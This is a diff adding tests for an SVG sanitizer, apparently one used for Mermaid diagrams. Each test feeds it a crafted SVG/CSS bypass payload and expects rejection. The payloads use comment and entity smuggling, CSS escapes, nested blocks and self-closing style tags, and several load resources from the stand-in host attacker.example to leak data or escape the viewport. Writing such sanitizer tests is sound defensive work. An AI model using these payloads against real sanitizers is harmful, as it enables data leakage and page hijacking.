@@ -74,3 +74,299 @@ test("SVG admission checks the full tag name before the element allowlist", () =
     }
   }
 });
+
+test("SVG CSS scanner closes comment, escape, string-url, and nested-block bypasses", () => {
+  for (const validate of validators) {
+    // Bypass A: `/*` inside CSS strings must never comment out trailing rules.
+    assert.throws(
+      () => validate('<svg><style>.a{content:"/*"}.b{background:url("https://attacker.example/leak")}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate("<svg><style>.a{content:'/*'}.b{position:fixed;inset:0}</style></svg>", "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{content:"/*"}:host{color:red}</style></svg>', "test"),
+      /shadow CSS/,
+    );
+    assert.throws(
+      () => validate(String.raw`<svg><style>.a{content:"\\"/*"}.b{position:fixed}</style></svg>`, "test"),
+      /malformed SVG CSS/,
+    );
+    assert.throws(
+      () => validate(String.raw`<svg><style>.a{content:"\\\"/*"}.b{position:fixed}</style></svg>`, "test"),
+      /viewport-escaping CSS/,
+    );
+
+    // Bypass B: CSS escapes must never synthesize `/*` comments or token boundaries.
+    assert.throws(
+      () => validate(String.raw`<svg><style>@layer \2f\2a;@import url("https://attacker.example/evil.css");</style></svg>`, "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate(String.raw`<svg><style>.a{--x:\7d;position:fixed}</style></svg>`, "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate(String.raw`<svg><style>.a{--x:\22;background:url("https://attacker.example/leak")}</style></svg>`, "test"),
+      /external CSS resource/,
+    );
+
+    // Bypass C: `url(#` inside strings must not shadow real external `url(...)` calls.
+    assert.throws(
+      () => validate('<svg><style>.a{content:"url(#";background:url("https://attacker.example/leak")}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><text style=\'content:"url(#";background:url("https://attacker.example/leak")\'>x</text></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><rect fill=\'"url(#" url("https://attacker.example/leak")\'/></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><rect cursor=\'url(#a/*), url("https://attacker.example/cur")\'/></svg>', "test"),
+      /external CSS resource/,
+    );
+
+    // Bypass D: `}` inside strings and nested blocks must not break declaration inspection.
+    assert.throws(
+      () => validate('<svg><style>.a{content:"}";position:fixed;inset:0;z-index:999999}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{content:"}";position:absolute;inset:0}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>@media all{.ok{color:red}.evil{position:fixed;inset:0}}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>@layer base{@supports (display:block){.a{&{position:fixed;inset:0}}}}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{.b{color:red}position:fixed}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>svg{position:absolute;&{inset:0}}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>svg{position:absolute}svg{top:0;left:0}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg style="inset:0"><style>svg{position:absolute}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+
+    // Escaped / comment-interleaved declarations, selectors, functions, and unquoted URLs.
+    assert.throws(
+      () => validate(String.raw`<svg><style>.a{p\6fsition:f\69xed}</style></svg>`, "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{position/*c*/:/*c*/fixed}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{pos/*c*/ition:fix/*c*/ed}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{position:sticky}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{--p:fixed;position:var(--p)}</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{fill:url(https://attacker.example/leak/*)}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{fill:url(#a/*);background:url(https://attacker.example/leak/*)}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate(String.raw`<svg><style>.a{fill:url(\0#ok)}</style></svg>`, "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{background:image-set("https://attacker.example/a.png" 1x)}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate(String.raw`<svg><style>.a{background:\69mage-set("https://attacker.example/a.png" 1x)}</style></svg>`, "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{background:src("https://attacker.example/a.png")}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{background:image("https://attacker.example/a.png")}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{background:cross-fade(50% "https://attacker.example/a.png", transparent)}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><style>.a{background:element(#victim)}</style></svg>', "test"),
+      /external CSS resource/,
+    );
+    assert.throws(
+      () => validate('<svg><style>:is(:host){color:red}</style></svg>', "test"),
+      /shadow CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>::/*c*/sl/*c*/otted(*){color:red}</style></svg>', "test"),
+      /shadow CSS/,
+    );
+
+    // XML-vs-HTML rawtext differential smuggling inside <style>.
+    assert.throws(
+      () => validate('<svg><style>&#x2f;*;svg{position:fixed;inset:0}*&#x2f;</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>a{content:"x"}&quot;;svg{position:fixed}&quot;</style></svg>', "test"),
+      /viewport-escaping CSS/,
+    );
+    assert.throws(
+      () => validate('<svg><style>a{fill:url("&#35;ok")}</style></svg>', "test"),
+      /character references/,
+    );
+
+    // Fail-closed on malformed CSS tokens and unbalanced delimiters.
+    for (const malformed of [
+      '<svg><style>/* unclosed comment</style></svg>',
+      '<svg><style>.a{content:"unclosed}</style></svg>',
+      "<svg><style>.a{content:'unclosed}</style></svg>",
+      '<svg><style>.a{content:"bad\nstring"}</style></svg>',
+      '<svg><style>.a{fill:url(/* local */ #fill)}</style></svg>',
+      '<svg><style>.a{fill:url(#a b)}</style></svg>',
+      '<svg><style>.a{fill:url(#a(b))}</style></svg>',
+      '<svg><style>.a{fill:url("#ok" cross-origin(anonymous))}</style></svg>',
+      '<svg><style>.a{color:red</style></svg>',
+      '<svg><style>.a{color:red}}</style></svg>',
+      '<svg><style>.a{filter:drop-shadow(0 0 2px #000}</style></svg>',
+      '<svg><style>.a[data-x="1"{color:red}</style></svg>',
+      '<svg><style>.a{color:red\\</style></svg>',
+      '<svg><style>.a{color:red\\\n}</style></svg>',
+    ]) {
+      assert.throws(() => validate(malformed, "test"), /malformed SVG CSS/);
+    }
+    assert.throws(() => validate('<svg><rect fill="/* unclosed"/></svg>', "test"), /malformed SVG URL references/);
+    assert.throws(() => validate('<svg><rect fill="url(#a"/></svg>', "test"), /malformed SVG URL references/);
+
+    // Deeply nested blocks and long comment-bridged chains must remain iterative and linear-time.
+    const deepSafe = `${"@media all{".repeat(2_000)}.a{fill:#fff}${"}".repeat(2_000)}`;
+    assert.doesNotThrow(() => validate(`<svg><style>${deepSafe}</style></svg>`, "test"));
+    const deepUnsafe = `${"@media all{".repeat(2_000)}.a{position:fixed}${"}".repeat(2_000)}`;
+    assert.throws(() => validate(`<svg><style>${deepUnsafe}</style></svg>`, "test"), /viewport-escaping CSS/);
+    const longCommentChain = `.a{font-family:${"x/*c*/".repeat(2_000)}y}`;
+    assert.doesNotThrow(() => validate(`<svg><style>${longCommentChain}</style></svg>`, "test"));
+  }
+});
+
+test("SVG safety closes Round 1 browser-verified position, self-closing style, entity-in-comment, entity-case, and NUL bypasses", () => {
+  for (const validate of validators) {
+    // P0-1 + P1-1: `position` must enforce a strict safe-keyword allowlist.
+    for (const svg of [
+      '<svg><style>@function --p(){result:fixed}svg{position:--p();inset:0}</style></svg>',
+      '<svg style="position:--p();inset:0"><style>@function --p(){result:fixed}</style></svg>',
+      '<svg><style>@function --p(){result:absolute}svg{position:--p();inset:0}</style></svg>',
+      String.raw`<svg><style>@function --p(){result:fixed}svg{position:--\70();inset:0}</style></svg>`,
+      '<svg><style>svg{position:-webkit-sticky;top:0}</style></svg>',
+      '<svg><style>svg{position:first-valid(fixed)}</style></svg>',
+      '<svg><style>svg{position:toggle(static, fixed)}</style></svg>',
+      '<svg><style>svg{position:relative fixed}</style></svg>',
+      '<svg><style>svg{position:relative !important extra}</style></svg>',
+      '<svg><style>svg{position:absolute;position-area:center}</style></svg>',
+      '<svg><style>svg{position:absolute;inset-area:span-all}</style></svg>',
+    ]) {
+      assert.throws(() => validate(svg, "test"), /viewport-escaping CSS/, svg);
+    }
+
+    // P0-2: Self-closing `<style/>` is forbidden outside direct SVG foreign-content context.
+    for (const svg of [
+      '<svg><desc><style/>svg{position:fixed}/*</desc></svg>',
+      '<svg><title><style/>@import "https://attacker.example/evil.css";/*</title></svg>',
+      '<svg><desc><g><style/>svg{position:fixed}/*</g></desc></svg>',
+      '<svg><foreignObject><div/></foreignObject><style/>svg{position:fixed}/*</svg>',
+      '<svg><desc><a/></desc><style/>svg{position:fixed}/*</svg>',
+      '<svg><desc/><style/>svg{position:fixed}/*</svg>',
+      '<svg><foreignObject/><style/>svg{position:fixed}/*</svg>',
+    ]) {
+      assert.throws(() => validate(svg, "test"), /style must contain text only/, svg);
+    }
+    assert.doesNotThrow(() => validate("<svg><style/></svg>", "test"));
+
+    // P0-3: Unresolved HTML5 character references inside CSS comments and URL attributes fail closed.
+    for (const svg of [
+      '<svg><style>/*&ast;/svg{position:fixed}/*&ast;*/</style></svg>',
+      '<svg><style>/*&ast;/@import "https://attacker.example/evil.css";/*&ast;*/</style></svg>',
+      '<svg><text style="/*&ast;/position:fixed;/*&ast;*/">x</text></svg>',
+      '<svg><rect fill="/*&ast;/url(https://attacker.example/leak)/*&ast;*/"/></svg>',
+    ]) {
+      assert.throws(() => validate(svg, "test"), /character references/, svg);
+    }
+    assert.doesNotThrow(() =>
+      validate('<svg><style>/* a &amp; b */ text { content: "a &lt; b"; }</style></svg>', "test"),
+    );
+
+    // P0-4: Case-sensitive named character reference decoding must not over-decode `&SOL;` / `&APOS;`.
+    for (const svg of [
+      '<svg><text style="&SOL;*;position:fixed;*&SOL;">x</text></svg>',
+      '<svg><text style="content:&APOS;;position:fixed;&APOS;">x</text></svg>',
+    ]) {
+      assert.throws(() => validate(svg, "test"), /character references|viewport-escaping CSS/, svg);
+    }
+    assert.doesNotThrow(() =>
+      validate('<svg><text style=\'fill:url(&quot;#ok&quot;)\'>x</text></svg>', "test"),
+    );
+
+    // P2-1: Numeric `&#0;` / surrogates / out-of-range and raw U+0000 map to U+FFFD, never `#ok`.
+    for (const svg of [
+      '<svg><image href="&#0;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="&#x0000;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="&#xD800;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="&#x110000;#ok" width="10" height="10"/></svg>',
+      '<svg><image href="\0#ok" width="10" height="10"/></svg>',
+    ]) {
+      assert.throws(() => validate(svg, "test"), /external resource/, svg);
+    }
+  }
+});
+
+test("SVG CSS scanner preserves legitimate Mermaid styles and benign string literals", () => {
+  for (const validate of validators) {
+    const safeStyles = [
+      '/* header */ .node { font-family: "trebuchet ms", verdana; fill: #fff; stroke: #333; }',
+      '.edgePath path { fill: none; marker-end: url(#arrowhead); }',
+      '.edgePath path { fill: /* local */ url(#arrowhead); stroke: url("#arrowhead" /* local */); }',
+      '.node { fill: url(#a/*); }',
+      '.label { content: "a}b"; --position: fixed; --inset: 0; --top: 0; }',
+      '.label { content: "/* not a comment"; } .label2 { content: "url(#"; fill: #123456; }',
+      '.label { content: "@import \'https://example.com\'"; } .label2 { content: ":host ::slotted(*)"; }',
+      '.label { content: "line1\\\nline2"; }',
+      '@keyframes dash { to { stroke-dashoffset: 0; } }',
+      '@media (prefers-color-scheme: dark) { .node { fill: #222; } }',
+      '@supports (position: fixed) { .node { fill: #fff; } }',
+      'div.mermaidTooltip { position: absolute; pointer-events: none; z-index: 100; }',
+      '.badge { position: relative; top: 2px; left: 4px; }',
+      '.box { position: static; } .box2 { position: relative !important; }',
+    ];
+    for (const css of safeStyles) {
+      assert.doesNotThrow(() => validate(`<svg><style>${css}</style><text>ok</text></svg>`, "test"), css);
+    }
+  }
+});
